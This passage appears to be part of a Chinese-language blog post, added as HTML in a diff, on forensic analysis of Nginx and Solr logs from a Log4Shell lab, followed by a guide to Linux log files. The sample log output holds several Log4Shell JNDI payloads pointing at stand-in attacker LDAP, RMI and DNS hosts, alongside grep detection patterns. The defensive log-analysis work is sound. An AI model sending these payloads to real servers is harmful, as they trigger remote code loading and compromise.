+<td>11</td>
+<td>攻击侧类托管 HTTP</td>
+<td>Common Log 风格</td>
+</tr>
+</tbody></table>
+<h2 id="命令测试"><a href="#命令测试" class="headerlink" title="命令测试"></a>命令测试</h2><p>我的环境的 Nginx 字段映射：</p>
+<table>
+<thead>
+<tr>
+<th align="left">字段</th>
+<th align="left">值</th>
+<th align="left">含义</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">$1</td>
+<td align="left">172.18.0.1</td>
+<td align="left">$remote_addr 客户端 IP（本机经 docker-proxy 回来，所以是网关 IP）</td>
+</tr>
+<tr>
+<td align="left">$2&#x2F;$3</td>
+<td align="left">- -</td>
+<td align="left">$remote_user 等占位</td>
+</tr>
+<tr>
+<td align="left">[$4 $5]</td>
+<td align="left">时间 + 时区</td>
+<td align="left">UTC，与 Solr 日志同源，方便对齐</td>
+</tr>
+<tr>
+<td align="left">“$6 $7 $8”</td>
+<td align="left"><code>GET /solr/admin/cores?action=$&#123;jndi:...&#125; HTTP/1.1</code></td>
+<td align="left">$request，payload 完整保留</td>
+</tr>
+<tr>
+<td align="left">$9</td>
+<td align="left">400</td>
+<td align="left">状态码</td>
+</tr>
+<tr>
+<td align="left">$10</td>
+<td align="left">297</td>
+<td align="left">响应字节数</td>
+</tr>
+<tr>
+<td align="left">“$11”</td>
+<td align="left">-</td>
+<td align="left">Referer</td>
+</tr>
+<tr>
+<td align="left">“$12”</td>
+<td align="left">curl&#x2F;8.22.0</td>
+<td align="left">User-Agent</td>
+</tr>
+<tr>
+<td align="left">“$13”</td>
+<td align="left">-</td>
+<td align="left">X-Forwarded-For</td>
+</tr>
+</tbody></table>
+<h2 id="基础工具说明"><a href="#基础工具说明" class="headerlink" title="基础工具说明"></a>基础工具说明</h2><ul>
+<li><strong>grep</strong>：文本过滤工具，按模式匹配日志行<ul>
+<li><code>-n</code>：输出匹配内容的行号</li>
+<li><code>-E</code>：启用扩展正则表达式</li>
+<li><code>-F</code>：固定字符串匹配，不解析正则</li>
+<li><code>-o</code>：只输出匹配到的片段，不输出整行</li>
+<li><code>-v</code>：反向匹配，排除符合条件的行</li>
+</ul>
+</li>
+<li><strong>awk</strong>：文本处理、字段切割工具，适合结构化提取日志字段<ul>
+<li><code>-F&#39;&quot;&#39;</code>：指定双引号作为字段分隔符</li>
+<li><code>NR</code>：当前行号</li>
+<li><code>$数字</code>：分割后的第 N 个字段</li>
+<li><code>print</code>：输出内容</li>
+</ul>
+</li>
+</ul>
+<h2 id="access-log-基础命令"><a href="#access-log-基础命令" class="headerlink" title="access.log 基础命令"></a>access.log 基础命令</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">cd</span> /home/d/ctf/log4j-repro/logs-practice</span><br><span class="line">LOG=access.log</span><br><span class="line"></span><br><span class="line"><span class="comment"># 1. 全形态 payload（推荐：覆盖明文/编码/混淆）</span></span><br><span class="line">grep -nE <span class="string">&#x27;\$\&#123;.*(jndi|lower|upper|env|sys)|%24%7[bB]&#x27;</span> <span class="variable">$LOG</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 2. 只匹配明文 $&#123;jndi —— 会漏掉编码和混淆，用于体会覆盖不全</span></span><br><span class="line">grep -nF <span class="string">&#x27;$&#123;jndi&#x27;</span> <span class="variable">$LOG</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 3. 结构化提取：请求行、UA、Referer</span></span><br><span class="line">awk -F<span class="string">&#x27;&quot;&#x27;</span> <span class="string">&#x27;&#123;print NR&quot;: &quot;$2&quot; | ua=&quot;$6&quot; | ref=&quot;$4&#125;&#x27;</span> <span class="variable">$LOG</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 4. body 载体（默认格式看不到的那类）</span></span><br><span class="line">grep -oE <span class="string">&#x27;body=&quot;[^&quot;]*&quot;&#x27;</span> <span class="variable">$LOG</span> | grep -v <span class="string">&#x27;body=&quot;-&quot;&#x27;</span> </span><br><span class="line"></span><br><span class="line"><span class="comment"># 5. 统计</span></span><br><span class="line">awk <span class="string">&#x27;&#123;print $1&#125;&#x27;</span> <span class="variable">$LOG</span> | <span class="built_in">sort</span> | <span class="built_in">uniq</span> -c | <span class="built_in">sort</span> -rn     <span class="comment"># 源 IP</span></span><br><span class="line">awk <span class="string">&#x27;&#123;print $9&#125;&#x27;</span> <span class="variable">$LOG</span> | <span class="built_in">sort</span> | <span class="built_in">uniq</span> -c                <span class="comment"># 状态码</span></span><br><span class="line">awk -F<span class="string">&#x27;&quot;&#x27;</span> <span class="string">&#x27;&#123;print $6&#125;&#x27;</span> <span class="variable">$LOG</span> | <span class="built_in">sort</span> | <span class="built_in">uniq</span> -c | <span class="built_in">sort</span> -rn  <span class="comment"># UA</span></span><br><span class="line">grep -oE <span class="string">&#x27;xff=&quot;[^&quot;]*&quot;&#x27;</span> <span class="variable">$LOG</span> | <span class="built_in">sort</span> | <span class="built_in">uniq</span> -c          <span class="comment"># XFF</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 6. 慢请求（rt &gt; 1s）</span></span><br><span class="line">grep -E <span class="string">&#x27;rt=[1-9][0-9]*\.&#x27;</span> <span class="variable">$LOG</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 7. URL 解码</span></span><br><span class="line">awk -F<span class="string">&#x27;&quot;&#x27;</span> <span class="string">&#x27;/%24%7B/ &#123;print $2&#125;&#x27;</span> <span class="variable">$LOG</span> \</span><br><span class="line">  | python3 -c <span class="string">&#x27;import sys,urllib.parse;print(urllib.parse.unquote(sys.stdin.read()))&#x27;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 8. request_id</span></span><br><span class="line">grep -oE <span class="string">&#x27;rid=[a-f0-9]+&#x27;</span> <span class="variable">$LOG</span> | <span class="built_in">sort</span> -u | <span class="built_in">wc</span> -l</span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p>需要注意：<code>$&#123;$&#123;lower:j&#125;ndi:...&#125;</code>这种混淆payload ，因为<code>grep &#39;$&#123;jndi&#39;</code>会漏查，必须用 <code>\$\&#123;.*</code> 或按 <code>jndi|lower</code> 搜。</p>
+</blockquote>
+<p>输出实例：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line">┌──(root㉿kali)-[/home/d/ctf/log4j-repro/logs-practice]</span><br><span class="line">└─# grep -nF <span class="string">&#x27;$&#123;jndi&#x27;</span> <span class="variable">$LOG</span></span><br><span class="line">8:203.0.113.45 - - [09/Dec/2026:13:03:41 +0000] <span class="string">&quot;GET /solr/admin/cores?action=<span class="variable">$&#123;jndi:ldap://203.0.113.45:1389/Exploit&#125;</span> HTTP/1.1&quot;</span> 400 296 <span class="string">&quot;-&quot;</span> <span class="string">&quot;curl/8.22.0&quot;</span> xff=<span class="string">&quot;-&quot;</span> host=<span class="string">&quot;127.0.0.1&quot;</span> rt=0.006 urt=0.006 rid=ed9a7d6def32474c887573cb52c86aaa body=<span class="string">&quot;-&quot;</span></span><br><span class="line"></span><br><span class="line">9:203.0.113.45 - - [09/Dec/2026:13:03:44 +0000] <span class="string">&quot;GET /solr/admin/cores?action=<span class="variable">$&#123;jndi:dns://203.0.113.45:53/x&#125;</span> HTTP/1.1&quot;</span> 400 294 <span class="string">&quot;-&quot;</span> <span class="string">&quot;curl/8.22.0&quot;</span> xff=<span class="string">&quot;-&quot;</span> host=<span class="string">&quot;127.0.0.1&quot;</span> rt=0.003 urt=0.003 rid=a51eb9599bf5d0dbc11e68f88e881a6b body=<span class="string">&quot;-&quot;</span></span><br><span class="line"></span><br><span class="line">20:192.0.2.77 - - [09/Dec/2026:13:08:20 +0000] <span class="string">&quot;GET /solr/admin/cores?action=STATUS HTTP/1.1&quot;</span> 200 1128 <span class="string">&quot;-&quot;</span> <span class="string">&quot;<span class="variable">$&#123;jndi:ldap://192.0.2.77:1389/u&#125;</span>&quot;</span> xff=<span class="string">&quot;-&quot;</span> host=<span class="string">&quot;127.0.0.1&quot;</span> rt=0.009 urt=0.009 rid=6241b83046439eb9f91f47a62257d569 body=<span class="string">&quot;-&quot;</span></span><br><span class="line"></span><br><span class="line">22:192.0.2.77 - - [09/Dec/2026:13:09:10 +0000] <span class="string">&quot;GET /solr/ HTTP/1.1&quot;</span> 200 16555 <span class="string">&quot;<span class="variable">$&#123;jndi:ldap://192.0.2.77:1389/r&#125;</span>&quot;</span> <span class="string">&quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36&quot;</span> xff=<span class="string">&quot;-&quot;</span> host=<span class="string">&quot;127.0.0.1&quot;</span> rt=0.020 urt=0.020 rid=d93f2b7a94d1bc78bc72847604193833 body=<span class="string">&quot;-&quot;</span></span><br><span class="line"></span><br><span class="line">24:198.51.100.23 - - [09/Dec/2026:13:10:05 +0000] <span class="string">&quot;POST /solr/admin/cores HTTP/1.1&quot;</span> 400 295 <span class="string">&quot;-&quot;</span> <span class="string">&quot;python-requests/2.31.0&quot;</span> xff=<span class="string">&quot;-&quot;</span> host=<span class="string">&quot;127.0.0.1&quot;</span> rt=0.004 urt=0.004 rid=d83c1197c930ba66b0f227790e94ef14 body=<span class="string">&quot;action=<span class="variable">$&#123;jndi:rmi://198.51.100.23:1099/x&#125;</span>&quot;</span></span><br><span class="line"></span><br><span class="line">43:203.0.113.45 - - [09/Dec/2026:13:18:30 +0000] <span class="string">&quot;GET /solr/admin/cores?action=<span class="variable">$&#123;jndi:ldap://203.0.113.45:1389/c&#125;</span> HTTP/1.1&quot;</span> 400 297 <span class="string">&quot;-&quot;</span> <span class="string">&quot;Nuclei - Open-source project (github.com/projectdiscovery/nuclei)&quot;</span> xff=<span class="string">&quot;-&quot;</span> host=<span class="string">&quot;127.0.0.1&quot;</span> rt=0.005 urt=0.005 rid=bd14d5a14b97ed7effec93dc25bb0b86 body=<span class="string">&quot;-&quot;</span></span><br></pre></td></tr></table></figure>
+
+
+
+<h2 id="solr-log-基础命令"><a href="#solr-log-基础命令" class="headerlink" title="solr.log 基础命令"></a>solr.log 基础命令</h2><blockquote>
+<p>该漏洞专项，列出这个参数</p>
+</blockquote>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line">SLOG=solr.log</span><br><span class="line"></span><br><span class="line"><span class="comment"># 只看带时间戳的行，过滤异常栈</span></span><br><span class="line">grep -E <span class="string">&#x27;^[0-9]&#123;4&#125;-[0-9]&#123;2&#125;-[0-9]&#123;2&#125; &#x27;</span> <span class="variable">$SLOG</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 找 lookup 目标（明文被剥壳后只剩 URL）</span></span><br><span class="line">grep -nE <span class="string">&#x27;Unsupported operation: (ldap|rmi|dns)://&#x27;</span> <span class="variable">$SLOG</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 找原始 payload（请求参数行）</span></span><br><span class="line">grep -nF <span class="string">&#x27;$&#123;&#x27;</span> <span class="variable">$SLOG</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 按级别统计</span></span><br><span class="line">grep -oE <span class="string">&#x27; (INFO|ERROR|WARN) &#x27;</span> <span class="variable">$SLOG</span> | <span class="built_in">sort</span> | <span class="built_in">uniq</span> -c</span><br></pre></td></tr></table></figure>
+
+
+
+<h2 id="跨源关联"><a href="#跨源关联" class="headerlink" title="跨源关联"></a>跨源关联</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 1) 从 access.log 取攻击时间</span></span><br><span class="line">grep -E <span class="string">&#x27;jndi|%24%7B|lower:j&#x27;</span> access.log | awk -F<span class="string">&#x27;[][]&#x27;</span> <span class="string">&#x27;&#123;print $2&#125;&#x27;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 2) 用同一时间片去应用日志找证据</span></span><br><span class="line">grep <span class="string">&#x27;13:0[3-9]&#x27;</span> solr.log | grep -E <span class="string">&#x27;jndi|ldap://|rmi://|Unsupported&#x27;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 3) 回连侧：LDAP 查询了哪些名字</span></span><br><span class="line">grep <span class="string">&#x27;LDAP search&#x27;</span> ldap.log</span><br><span class="line"></span><br><span class="line"><span class="comment"># 4) 回连侧：受害机什么时候拉取恶意类</span></span><br><span class="line">grep <span class="string">&#x27;Exploit.class&#x27;</span> httpd.log</span><br><span class="line"></span><br><span class="line"><span class="comment"># 5) 判断哪些载荷真正触发（有 ldap/httpd 记录）vs 只有 access 记录</span></span><br></pre></td></tr></table></figure>
+
+
+
+
+
+<h1 id="Linux-日志分析"><a href="#Linux-日志分析" class="headerlink" title="Linux 日志分析"></a>Linux 日志分析</h1><p>Linux系统拥有非常灵活和强大的日志功能，可以保存几乎所有的操作记录包括内核、服务和其它应用程序等在内的运行信息，并可以从中检索出我们需要的信息。 </p>
+<p>这个是最方便的。</p>
+<h2 id="核心日志文件位置"><a href="#核心日志文件位置" class="headerlink" title="核心日志文件位置"></a>核心日志文件位置</h2><p>Linux 的日志通常集中在 <code>/var/log/</code> 目录下，下面介绍几个常见的分类：</p>
+<p><strong>1. <code>/var/log/secure</code>（CentOS&#x2F;RedHat） 或 <code>/var/log/auth.log</code>（Ubuntu&#x2F;Debian）</strong></p>
+<ul>
+<li><strong>地位</strong>：<strong>重要</strong>。这是身份验证日志。</li>
+<li><strong>记录内容</strong>：SSH 登录成功&#x2F;失败、sudo 提权、su 切换用户、定时任务 (cron) 执行等。任何试图获取系统权限的行为都会在这里留下痕迹。</li>
+</ul>
+<p><strong>2. <code>/var/log/cron</code></strong></p>
+<ul>
+<li><strong>地位</strong>：持久化后门排查区。</li>
+<li><strong>记录内容</strong>：定时任务的执行记录。攻击者经常用 <code>crontab -e</code> 写入反弹 Shell 或挖矿脚本，这里会有明显的执行记录。</li>
+</ul>
+<p><strong>3. <code>/var/log/messages</code> 或 <code>/var/log/syslog</code></strong></p>
+<ul>
+<li><strong>地位</strong>：系统全局日志。</li>
+<li><strong>记录内容</strong>：内核消息、服务启动&#x2F;停止、网络接口变化、硬件报错等。如果攻击者把服务搞崩了，或者用 <code>systemctl</code> 启动了恶意服务，这里会有记录。</li>
+</ul>
+<p><strong>4. 用户目录下的 <code>~/.bash_history</code></strong></p>
+<ul>
+<li><strong>地位</strong>：直接暴露攻击者意图的“傻瓜日记”。</li>
+<li><strong>记录内容</strong>：用户执行过的所有历史命令（虽然老练的黑客会清除它，但新手经常忘记）。</li>
+</ul>
+<p><strong>5. <code>/var/log/nginx/access.log</code> 及 <code>/var/log/httpd/access_log</code></strong></p>
+<ul>
+<li><strong>地位</strong>：Web 入侵第一现场（这是上一篇 Web 日志的延伸，但在主机排查中同样关键）。</li>
+<li><strong>记录内容</strong>：记录了所有访问 Web 服务的 HTTP 请求。</li>
+<li><strong>排查重点</strong>：寻找 Webshell 的访问记录（如 <code>POST /upload/x.php</code>）、高频 404 扫描（目录爆破）、SQLi&#x2F;XSS 等攻击 Payload 特征。如果主机被入侵，这里通常是攻击者最初的入口。</li>
+</ul>
+<p><strong>6. <code>/var/log/btmp</code></strong></p>
+<ul>
+<li><strong>地位</strong>：失败的登录尝试记录（二进制文件）。</li>
+<li><strong>记录内容</strong>：记录所有失败的登录尝试（不仅仅是 SSH，也包括终端、FTP 等）。</li>
+<li><strong>排查重点</strong>：配合 <code>lastb</code> 命令使用。如果这个文件异常增大，说明服务器正在遭受严重的暴力破解攻击。</li>
+</ul>
+<p><strong>7. <code>/var/log/wtmp</code></strong></p>
+<ul>
+<li><strong>地位</strong>：成功的登录和系统状态记录（二进制文件）。</li>
+<li><strong>记录内容</strong>：记录所有成功的用户登录、注销、系统启动和关机事件。</li>
+<li><strong>排查重点</strong>：配合 <code>last</code> 命令使用。用于追溯攻击者是在什么时间点、从哪个 IP 成功登录进来的。</li>
+</ul>
+<p><strong>8. <code>/var/log/lastlog</code></strong></p>
+<ul>
+<li><strong>地位</strong>：所有用户的最近一次登录信息（二进制文件）。</li>
+<li><strong>记录内容</strong>：记录每个系统用户最后一次登录的时间。</li>
+<li><strong>排查重点</strong>：使用 <code>lastlog</code> 命令查看。如果发现某个长期不用的系统账号（如 <code>bin</code>、<code>daemon</code>）突然有了最近的登录记录，极大概率是被“克隆”或后门账户。</li>
+</ul>
+<p><strong>9. <code>/var/log/faillog</code></strong></p>
+<ul>
+<li><strong>地位</strong>：用户登录失败的详细记录（二进制文件）。</li>
+<li><strong>记录内容</strong>：记录每个用户登录失败的次数，以及失败后锁定账户的策略。</li>
+<li><strong>排查重点</strong>：配合 <code>faillog -a</code> 命令查看。常用于研判账号是否被锁定，或者攻击者是否在针对特定高权限账号进行密码喷洒。</li>
+</ul>
+<p><strong>10. <code>/var/log/yum.log</code> 或 <code>/var/log/dpkg.log</code></strong></p>
+<ul>
+<li><strong>地位</strong>：软件包安装&#x2F;卸载记录。</li>
+<li><strong>记录内容</strong>：记录系统层面使用 yum&#x2F;apt 安装或卸载软件的时间、包名。</li>
+<li><strong>排查重点</strong>：攻击者有时会通过包管理器安装恶意工具（如编译环境 gcc、网络工具 nc 等）。如果发现近期安装了与业务无关的软件，需要高度警惕。</li>
+</ul>
+<p><strong>11. <code>/var/log/dmesg</code> 及 <code>/var/log/kern.log</code></strong></p>
+<ul>
+<li><strong>地位</strong>：内核与硬件层日志。</li>
+<li><strong>记录内容</strong>：系统启动时的硬件检测、内核报错、OOM（内存耗尽）杀死进程的记录。</li>
+<li><strong>排查重点</strong>：如果攻击者利用内核漏洞提权，或者系统遭受了资源耗尽型攻击（如挖矿导致内存溢出），这里会有记录。</li>
+</ul>
+<p><strong>12. <code>/var/log/audit/audit.log</code></strong></p>
+<ul>
+<li><strong>地位</strong>：系统审计日志（最高权限监控）。</li>
+<li><strong>记录内容</strong>：如果系统开启了 <code>auditd</code> 服务，这里会记录极其详细的系统调用、文件访问、命令执行记录。</li>
+<li><strong>排查重点</strong>：这是高级应急响应的利器。例如，可以配置规则监控 <code>/etc/passwd</code> 文件的修改，任何读取或写入的进程都会被记录下来。</li>
+</ul>
+<p><strong>13. <code>/var/log/sudo.log</code>（部分系统默认不开启，需在 <code>/etc/sudoers</code> 中配置）</strong></p>
+<ul>
+<li><strong>地位</strong>：sudo 提权专属记录。</li>
+<li><strong>记录内容</strong>：记录谁、在哪个终端、执行了什么 sudo 命令。</li>
+<li><strong>排查重点</strong>：寻找异常用户执行高权限命令的痕迹，比如 <code>sudo cat /etc/shadow</code> 或 <code>sudo bash</code>。</li>
+</ul>
+<p><strong>14. <code>/var/log/secure</code> 中的 <code>su</code> 记录</strong></p>
+<ul>
+<li><strong>地位</strong>：用户切换记录（在 secure&#x2F;auth.log 内部）。</li>
+<li><strong>记录内容</strong>：记录 <code>su</code> 命令的执行情况。</li>
+<li><strong>排查重点</strong>：普通用户频繁尝试 <code>su root</code> 失败，或者半夜某个普通用户突然 <code>su</code> 到了 root，都是横向移动或提权的强特征。</li>
+</ul>
+<p><strong>15. <code>/var/log/mysql/error.log</code> 或 <code>/var/log/mariadb/</code></strong></p>
+<ul>
+<li><strong>地位</strong>：数据库服务运行日志。</li>
+<li><strong>记录内容</strong>：数据库启动&#x2F;停止、连接报错、查询报错。</li>
+<li><strong>排查重点</strong>：排查数据库是否被暴力破解（大量 Access denied），或者是否有通过数据库提权（如 <code>UDF</code> 提权）造成的异常文件操作。</li>
+</ul>
+<h3 id="表格展示："><a href="#表格展示：" class="headerlink" title="表格展示："></a>表格展示：</h3><blockquote>
+<p>很多自研 &#x2F; 容器程序日志不一定放这里，有的输出到 stdout、自定义目录。</p>
+</blockquote>
+<table>
+<thead>
+<tr>
+<th align="left">序号</th>
+<th align="left">日志路径</th>
+<th align="left">说明（地位与排查重点）</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left"><strong>1</strong></td>
+<td align="left"><code>/var/log/secure</code> (CentOS&#x2F;RHEL) <code>/var/log/auth.log</code> (Ubuntu&#x2F;Debian)</td>
+<td align="left"><strong>身份验证日志（重中之重）</strong>。记录 SSH 登录成功&#x2F;失败、sudo 提权、su 切换用户、定时任务执行等。任何试图获取系统权限的行为都会在这里留痕。</td>
+</tr>
+<tr>
+<td align="left"><strong>2</strong></td>
+<td align="left"><code>/var/log/cron</code></td>
+<td align="left"><strong>持久化后门排查区</strong>。记录定时任务的执行情况。攻击者常利用 <code>crontab</code> 写入反弹 Shell 或挖矿脚本，这里会有明显的执行记录。</td>
+</tr>
+<tr>
+<td align="left"><strong>3</strong></td>
+<td align="left"><code>/var/log/messages</code> (CentOS) <code>/var/log/syslog</code> (Ubuntu)</td>
+<td align="left"><strong>系统全局日志</strong>。记录内核消息、服务启停、网络接口变化、硬件报错等。排查恶意服务启动或系统崩溃时需查看。</td>
+</tr>
+<tr>
+<td align="left"><strong>4</strong></td>
+<td align="left"><code>~/.bash_history</code></td>
+<td align="left"><strong>命令历史记录</strong>。直接暴露用户执行过的所有历史命令。新手黑客常忘记清理，是还原攻击链最直接的证据。</td>
+</tr>
+<tr>
+<td align="left"><strong>5</strong></td>
+<td align="left"><code>/var/log/nginx/access.log</code> <code>/var/log/httpd/access_log</code></td>
+<td align="left"><strong>Web 入侵第一现场</strong>。记录所有 HTTP 请求。重点排查 Webshell 访问记录、高频 404 扫描、SQLi&#x2F;XSS 等攻击 Payload 特征。</td>
+</tr>
+<tr>
+<td align="left"><strong>6</strong></td>
+<td align="left"><code>/var/log/btmp</code></td>
+<td align="left"><strong>失败登录记录（二进制文件）</strong>。配合 <code>lastb</code> 命令使用。若该文件异常增大，说明服务器正遭受严重的暴力破解攻击。</td>
+</tr>
+<tr>
+<td align="left"><strong>7</strong></td>
+<td align="left"><code>/var/log/wtmp</code></td>
+<td align="left"><strong>成功登录与系统状态记录（二进制文件）</strong>。配合 <code>last</code> 命令使用。用于追溯攻击者在什么时间、从哪个 IP 成功登录。</td>
+</tr>
+<tr>
+<td align="left"><strong>8</strong></td>
+<td align="left"><code>/var/log/lastlog</code></td>
+<td align="left"><strong>用户最近一次登录信息（二进制文件）</strong>。使用 <code>lastlog</code> 命令查看。若长期闲置的系统账号（如 bin、daemon）突然登录，极可能是后门&#x2F;克隆账户。</td>
+</tr>
+<tr>
+<td align="left"><strong>9</strong></td>
+<td align="left"><code>/var/log/faillog</code></td>
+<td align="left"><strong>用户登录失败详细记录（二进制文件）</strong>。配合 <code>faillog -a</code> 使用。常用于研判账号是否被锁定，或攻击者是否在针对高权限账号进行密码喷洒。</td>
+</tr>
+<tr>
+<td align="left"><strong>10</strong></td>
+<td align="left"><code>/var/log/yum.log</code> <code>/var/log/dpkg.log</code></td>
+<td align="left"><strong>软件包安装&#x2F;卸载记录</strong>。排查攻击者是否在近期安装了与业务无关的恶意工具（如编译环境 gcc、网络工具 nc 等）。</td>
+</tr>
+<tr>
+<td align="left"><strong>11</strong></td>
+<td align="left"><code>/var/log/dmesg</code> <code>/var/log/kern.log</code></td>
+<td align="left"><strong>内核与硬件层日志</strong>。排查是否利用内核漏洞提权，或系统是否遭受资源耗尽型攻击（如挖矿导致 OOM 内存溢出）。</td>
+</tr>
+<tr>
+<td align="left"><strong>12</strong></td>
+<td align="left"><code>/var/log/audit/audit.log</code></td>
+<td align="left"><strong>系统审计日志（最高权限监控）</strong>。若开启 <code>auditd</code> 服务，会记录极详细的系统调用、文件访问、命令执行。是高级应急响应利器。</td>
+</tr>
+<tr>
+<td align="left"><strong>13</strong></td>
+<td align="left"><code>/var/log/sudo.log</code></td>
+<td align="left"><strong>sudo 提权专属记录</strong>。记录谁在哪个终端执行了什么 sudo 命令。需在配置中开启。重点寻找异常用户执行高危命令的痕迹。</td>
+</tr>
+<tr>
+<td align="left"><strong>14</strong></td>
+<td align="left"><code>/var/log/secure</code> 中的 <code>su</code> 记录</td>
+<td align="left"><strong>用户切换记录（内嵌于认证日志中）</strong>。普通用户频繁 <code>su root</code> 失败，或半夜突然切换到 root，是横向移动或提权的强特征。</td>
+</tr>
+<tr>
+<td align="left"><strong>15</strong></td>
+<td align="left"><code>/var/log/mysql/error.log</code> 等</td>
+<td align="left"><strong>数据库运行日志</strong>。排查数据库是否被暴力破解（大量 Access denied），或是否有通过数据库提权（如 UDF 提权）造成的异常文件操作。</td>
+</tr>
+</tbody></table>
+<h3 id="不同系统的不同文件位置："><a href="#不同系统的不同文件位置：" class="headerlink" title="不同系统的不同文件位置："></a>不同系统的不同文件位置：</h3><table>
+<thead>
+<tr>
+<th align="left">路径</th>
+<th align="left">Debian&#x2F;Ubuntu</th>
+<th align="left">RHEL&#x2F;CentOS</th>
+<th align="left">内容</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left"><code>/var/log/syslog</code></td>
+<td align="left">✅</td>
+<td align="left">❌</td>
+<td align="left">系统总日志（除 auth 外的大部分）</td>
+</tr>
+<tr>
+<td align="left"><code>/var/log/messages</code></td>
+<td align="left">❌</td>
+<td align="left">✅</td>
+<td align="left">同上，RHEL 版</td>
+</tr>
+<tr>
+<td align="left"><code>/var/log/auth.log</code></td>
+<td align="left">✅</td>
+<td align="left">❌</td>
+<td align="left">认证、sudo、su、SSH 登录</td>
+</tr>
+<tr>
+<td align="left"><code>/var/log/secure</code></td>
+<td align="left">❌</td>
+<td align="left">✅</td>
+<td align="left">auth.log 的 RHEL 版</td>
+</tr>
+<tr>
+<td align="left"><code>/var/log/kern.log</code></td>
+<td align="left">✅</td>
+<td align="left">部分</td>
+<td align="left">内核消息</td>
+</tr>
+<tr>
+<td align="left"><code>/var/log/daemon.log</code></td>
+<td align="left">✅</td>
+<td align="left">部分</td>
+<td align="left">守护进程</td>
+</tr>
+<tr>
+<td align="left"><code>/var/log/user.log</code></td>
+<td align="left">✅</td>
+<td align="left">部分</td>
+<td align="left">用户态程序</td>
+</tr>
+<tr>
+<td align="left"><code>/var/log/mail.log / maillog</code></td>
+<td align="left">✅ &#x2F; ❌</td>
+<td align="left">❌ &#x2F; ✅</td>
+<td align="left">邮件</td>
+</tr>
+<tr>
+<td align="left"><code>/var/log/cron</code></td>
+<td align="left">❌（默认进 syslog）</td>
+<td align="left">✅</td>
+<td align="left">cron 执行记录</td>
+</tr>
+<tr>
+<td align="left"><code>/var/log/boot.log</code></td>
+<td align="left">✅</td>
+<td align="left">✅</td>
+<td align="left">开机过程</td>
+</tr>
+<tr>
+<td align="left"><code>/var/log/dmesg</code></td>
+<td align="left">✅</td>
+<td align="left">✅</td>
+<td align="left">内核环形缓冲快照（dmesg 同源）</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>这里要注意 Kali 上 <code>/var/log/</code> 里没有 <code>auth.log / syslog</code>，反正我这里没有，登录&#x2F;系统日志全走 <code>journald</code>（<code>/var/log/journal/</code>），下面我按照CentOS、Ubuntu这些主流的来写吧。</p>
+</blockquote>
+<h2 id="日志分析命令"><a href="#日志分析命令" class="headerlink" title="日志分析命令"></a>日志分析命令</h2><p>Linux 下常用的 shell 命令如：grep 、awk、egrep、find、sed</p>
+<h3 id="工具基础说明-参数"><a href="#工具基础说明-参数" class="headerlink" title="工具基础说明 + 参数"></a>工具基础说明 + 参数</h3><ul>
+<li>grep：文本匹配过滤工具<ul>
+<li><code>-n</code>：输出匹配行号</li>
+<li><code>-E / egrep</code>：扩展正则，等价 <code>grep -E</code></li>
+<li><code>-F</code>：固定字符串，不解析正则</li>
+<li><code>-o</code>：只输出匹配到的片段</li>
+<li><code>-v</code>：反向匹配，排除命中行</li>
+<li><code>-i</code>：忽略大小写</li>
+<li><code>-r</code>：递归目录查找文件</li>
+</ul>
+</li>
+<li>awk：流式文本处理，适合按字段切割、统计<ul>
+<li><code>-F</code>：指定字段分隔符</li>
+<li><code>NR</code>：当前行号</li>
+<li><code>$0</code>：整行内容</li>
+<li><code>$1,$2…</code>：分割后的第 1、2 字段 –&gt; <code>$ 符号</code></li>
+<li><code>print</code>：输出</li>
+</ul>
+</li>
+<li>find：文件搜索工具<ul>
+<li><code>-name</code>：按文件名匹配（支持通配）</li>
+<li><code>-type f</code>：只找普通文件</li>
+<li><code>-mtime</code>：按修改时间筛选</li>
+<li><code>-exec</code>：对搜到的文件执行后续命令</li>
+</ul>
+</li>
